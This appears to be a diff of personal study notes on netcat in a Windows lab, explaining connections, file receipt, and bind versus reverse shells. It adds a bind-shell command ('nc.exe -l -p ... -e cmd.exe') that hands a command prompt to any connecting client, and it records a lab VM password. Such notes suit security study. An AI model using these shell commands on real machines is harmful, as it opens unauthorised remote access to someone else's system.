@@ -8,5 +8,14 @@ in windows terminal:
 
 nc.exe [ip address] [port number] : command to enter connection 
 nc.exe [ip address] [port number] > [file] : receiving file while entering a connection 
+nc.exe -l -p [portnumber) -e cmd.exe : making server while having the client open a command line when making the connection 
 
 password for windows vm: Passw0rd!
+
+Shell: the current terminal tab being used 
+
+Bind shell: the listener is the victim 
+1. nc.exe -l -p [port number] -e cmd.exe
+when used on the client, the client can see the documents from the server's machine
+
+Reverse Shell: the listener is the attacker machine
